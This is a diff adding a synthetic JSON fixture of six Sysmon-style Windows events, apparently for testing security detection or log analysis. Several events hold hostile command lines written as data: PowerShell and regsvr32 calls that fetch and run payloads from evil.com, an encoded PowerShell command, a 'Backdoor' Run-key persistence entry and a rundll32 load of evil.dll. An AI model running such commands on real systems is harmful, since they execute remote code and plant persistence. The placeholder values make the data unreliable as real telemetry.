@@ -1,0 +1,102 @@
+{
+  "ExtractionDate": "2026-06-06T15:00:00Z",
+  "Hostname": "DESKTOP-SOC",
+  "TotalEvents": 6,
+  "EventIDSummary": {
+    "1": 4,
+    "3": 1,
+    "13": 1
+  },
+  "Events": [
+    {
+      "System_EventID": 1,
+      "System_TimeCreated": "2026-06-06T14:15:20Z",
+      "System_Computer": "DESKTOP-SOC",
+      "EventData_UtcTime": "2026-06-06 14:15:20.000",
+      "EventData_ProcessGuid": "{A1B2C3D4-1234-5678-ABCD-123456789012}",
+      "EventData_ProcessId": "4104",
+      "EventData_Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "EventData_FileVersion": "10.0.19041.1",
+      "EventData_Description": "Windows PowerShell",
+      "EventData_Product": "Microsoft® Windows® Operating System",
+      "EventData_Company": "Microsoft Corporation",
+      "EventData_OriginalFileName": "PowerShell.EXE",
+      "EventData_CommandLine": "powershell.exe -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAE0AZQBtAG8AcgB5AFMAdAByAGUAYQBtACgAWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAiAEgA...",
+      "EventData_CurrentDirectory": "C:\\Users\\Public\\",
+      "EventData_User": "DESKTOP-SOC\\Alice",
+      "EventData_LogonGuid": "{A1B2C3D4-1234-5678-ABCD-123456789013}",
+      "EventData_LogonId": "0x3f5c2",
+      "EventData_TerminalSessionId": "1",
+      "EventData_IntegrityLevel": "High",
+      "EventData_Hashes": "SHA256=1234567890ABCDEF1234567890ABCDEF1234567890ABCDEF1234567890ABCDEF",
+      "EventData_ParentProcessGuid": "{A1B2C3D4-1234-5678-ABCD-123456789011}",
+      "EventData_ParentProcessId": "2048",
+      "EventData_ParentImage": "C:\\Windows\\explorer.exe",
+      "EventData_ParentCommandLine": "C:\\Windows\\Explorer.EXE"
+    },
+    {
+      "System_EventID": 1,
+      "System_TimeCreated": "2026-06-06T14:16:10Z",
+      "System_Computer": "DESKTOP-SOC",
+      "EventData_UtcTime": "2026-06-06 14:16:10.000",
+      "EventData_ProcessId": "5012",
+      "EventData_Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "EventData_CommandLine": "powershell.exe -w hidden -nop -c \"IEX (New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')\"",
+      "EventData_CurrentDirectory": "C:\\Users\\Alice\\AppData\\Local\\Temp\\",
+      "EventData_User": "DESKTOP-SOC\\Alice",
+      "EventData_ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "System_EventID": 3,
+      "System_TimeCreated": "2026-06-06T14:20:00Z",
+      "System_Computer": "DESKTOP-SOC",
+      "EventData_UtcTime": "2026-06-06 14:20:00.000",
+      "EventData_ProcessId": "1122",
+      "EventData_Image": "C:\\Windows\\System32\\mstsc.exe",
+      "EventData_User": "DESKTOP-SOC\\Alice",
+      "EventData_Protocol": "tcp",
+      "EventData_Initiated": "true",
+      "EventData_SourceIsIpv6": "false",
+      "EventData_SourceIp": "192.168.1.100",
+      "EventData_SourceHostname": "DESKTOP-SOC",
+      "EventData_SourcePort": "49552",
+      "EventData_SourcePortName": "-",
+      "EventData_DestinationIsIpv6": "false",
+      "EventData_DestinationIp": "8.8.8.8",
+      "EventData_DestinationHostname": "dns.google",
+      "EventData_DestinationPort": "3389",
+      "EventData_DestinationPortName": "ms-wbt-server"
+    },
+    {
+      "System_EventID": 13,
+      "System_TimeCreated": "2026-06-06T14:25:00Z",
+      "System_Computer": "DESKTOP-SOC",
+      "EventData_UtcTime": "2026-06-06 14:25:00.000",
+      "EventData_EventType": "SetValue",
+      "EventData_ProcessId": "888",
+      "EventData_Image": "C:\\Windows\\System32\\reg.exe",
+      "EventData_TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Backdoor",
+      "EventData_Details": "C:\\Users\\Public\\backdoor.exe"
+    },
+    {
+      "System_EventID": 1,
+      "System_TimeCreated": "2026-06-06T14:30:00Z",
+      "System_Computer": "DESKTOP-SOC",
+      "EventData_UtcTime": "2026-06-06 14:30:00.000",
+      "EventData_ProcessId": "999",
+      "EventData_Image": "C:\\Windows\\System32\\rundll32.exe",
+      "EventData_CommandLine": "rundll32.exe C:\\Users\\Public\\evil.dll,EntryPoint",
+      "EventData_User": "DESKTOP-SOC\\Alice"
+    },
+    {
+      "System_EventID": 1,
+      "System_TimeCreated": "2026-06-06T14:35:00Z",
+      "System_Computer": "DESKTOP-SOC",
+      "EventData_UtcTime": "2026-06-06 14:35:00.000",
+      "EventData_ProcessId": "1001",
+      "EventData_Image": "C:\\Windows\\System32\\regsvr32.exe",
+      "EventData_CommandLine": "regsvr32.exe /s /u /i:http://evil.com/payload.sct scrobj.dll",
+      "EventData_User": "DESKTOP-SOC\\Alice"
+    }
+  ]
+}
